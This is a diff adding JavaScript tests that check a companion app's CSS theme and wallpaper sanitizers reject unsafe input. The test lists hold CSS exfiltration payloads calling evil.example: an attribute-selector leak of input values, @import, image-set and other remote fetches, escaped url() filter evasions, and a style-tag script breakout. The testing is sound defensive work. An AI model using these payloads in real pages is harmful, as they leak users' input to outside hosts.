@@ -10,6 +10,12 @@ import { writeState } from '../../companion/companion.mjs';
 import { RubatoPiBridge } from '../src/bridge.mjs';
 import { revokeMediaTokens, serveApp } from '../src/companion/apps.mjs';
 import { createCompanionService, handleCompanionRequest } from '../src/companion/service.mjs';
+import {
+  parseRoomWallpaper,
+  sanitizeAppThemeCss,
+  scopePortalCss,
+  scopeRoomCss,
+} from '../overlay/packages/shared/src/rubatoCompanionApps.ts';
 
 const get = (url, init) => serveApp(new Request(new URL(url, 'http://local'), init));
 async function setup(t, spec = {}) {
@@ -720,8 +726,24 @@ test('room.chatTheme decorates scoped wallpaperUrl and global /rubato/companion/
   await assert.rejects(() => themePost({ action: 'set', themeId: 'nonexistent' }), /themeId/);
   await assert.rejects(() => themePost({ action: 'set', appearance: 'neon' }), /appearance/);
   await assert.rejects(() => themePost({ action: 'set', overrides: { bogusToken: '#fff' } }), /Unknown theme override token/);
+  await assert.rejects(() => themePost({ action: 'set', overrides: { accent: 'var(--x, \\75rl(https://evil.example/a))' } }), /unsafe|valid CSS color/);
+  await assert.rejects(() => themePost({ action: 'set', overrides: { accent: 'rgb(1, 2, 3), rgb(4, 5, 6)' } }), /valid CSS color/);
   await assert.rejects(() => themePost({ action: 'set', customCss: 'x'.repeat(32 * 1024 + 1) }), /byte limit/);
   await assert.rejects(() => themePost({ action: 'set', customCss: '.x {} </style><script>1</script>' }), /forbidden/);
+  for (const badThemeCss of [
+    '@import url("https://evil.example/leak.css"); input[value^="a"] { background: url("https://evil.example/a"); }',
+    '@import "https://evil.example/leak.css";',
+    'input[value^="a"] { background: url("https://evil.example/a"); }',
+    '.a { background: image-set("https://evil.example/a.png" 1x); }',
+    '.a { background: -webkit-image-set("https://evil.example/a.png" 1x); }',
+    '.a { background: cross-fade(50% "https://evil.example/a.png", red); }',
+    '.a { background: src("https://evil.example/a.png"); }',
+    '.a { background: element(#secret); }',
+    '@font-face { font-family: x; src: local(a); }',
+    '.a { background: \\75rl("https://evil.example/a"); }',
+  ]) {
+    await assert.rejects(() => themePost({ action: 'set', customCss: badThemeCss }), /forbidden/);
+  }
 
   const set1 = await themePost({
     action: 'set',
@@ -752,4 +774,51 @@ test('room.chatTheme decorates scoped wallpaperUrl and global /rubato/companion/
   assert.equal('overrides' in reset.theme, false);
   assert.equal('customCss' in reset.theme, false);
   assert.equal(reset.theme.canUndo, false);
+});
+
+test('shared CSS and wallpaper helpers block external fetches, backslash escapes, and trailing gradient layers', () => {
+  const forbiddenCssPayloads = [
+    '@import url("https://evil.example/leak.css"); input[value^="a"] { background: url("https://evil.example/a"); }',
+    '@import "https://evil.example/leak.css";',
+    '& { background: url("https://evil.example/bg.png"); }',
+    '& { background: image-set("https://evil.example/bg.png" 1x); }',
+    '& { background: -webkit-image-set("https://evil.example/bg.png" 1x); }',
+    '& { background: cross-fade(50% "https://evil.example/bg.png", red); }',
+    '& { background: src("https://evil.example/bg.png"); }',
+    '& { background: element(#secret); }',
+    '@font-face { font-family: x; src: local(a); }',
+    '& { background: \\75rl("https://evil.example/bg.png"); }',
+    '& { background: u\\rl("https://evil.example/bg.png"); }',
+    '& { background: ur]l("https://evil.example/bg.png"); }',
+  ];
+  for (const payload of forbiddenCssPayloads) {
+    assert.equal(sanitizeAppThemeCss(payload), '', `sanitizeAppThemeCss must reject: ${payload}`);
+    assert.equal(scopeRoomCss(payload), '', `scopeRoomCss must reject: ${payload}`);
+    assert.equal(scopePortalCss(payload), '', `scopePortalCss must reject: ${payload}`);
+  }
+  assert.equal(sanitizeAppThemeCss('.a { color: red; } </style><script>1</script>'), '');
+  assert.equal(sanitizeAppThemeCss(':root { --radius: 12px; }'), ':root { --radius: 12px; }');
+  assert.equal(scopeRoomCss('.room-dock { gap: 24px; }'), '@scope ([data-rubato-apps-canvas]) {\n.room-dock { gap: 24px; }\n}');
+  assert.equal(scopePortalCss('.room-portal { border-radius: 20px; }'), '@scope ([data-rubato-room-portal]) {\n.room-portal { border-radius: 20px; }\n}');
+  // Escaped-backslash brace breakout stays neutralized and strictly inside @scope with zero remaining backslashes.
+  const escapedBrace = scopeRoomCss('.a { color: red; } \\\\} body { background: red; }');
+  assert.ok(escapedBrace.startsWith('@scope ([data-rubato-apps-canvas]) {\n'));
+  assert.equal(escapedBrace.includes('\\'), false);
+
+  for (const badWallpaper of [
+    'linear-gradient(135deg, #111, #222), image-set("https://evil.example/p.png" 1x)',
+    'linear-gradient(135deg, #111, #222), \\75rl(https://evil.example/p.png)',
+    'linear-gradient(135deg, #111, #222), cross-fade(50% red, blue)',
+    'linear-gradient(135deg, #111, #222), src("https://evil.example/p.png")',
+    'linear-gradient(135deg, #111, #222), element(#secret)',
+    'linear-gradient(135deg, #111, #222), linear-gradient(red, blue)',
+    'linear-gradient(135deg, rgb(1, 2, 3)',
+    'rgb(1, 2, 3), rgb(4, 5, 6)',
+  ]) {
+    assert.equal(parseRoomWallpaper(badWallpaper), null, `parseRoomWallpaper must reject: ${badWallpaper}`);
+  }
+  assert.equal(
+    parseRoomWallpaper('linear-gradient(145deg, var(--card), color-mix(in oklch, var(--info) 44%, var(--card)), var(--card))')?.kind,
+    'css',
+  );
 });
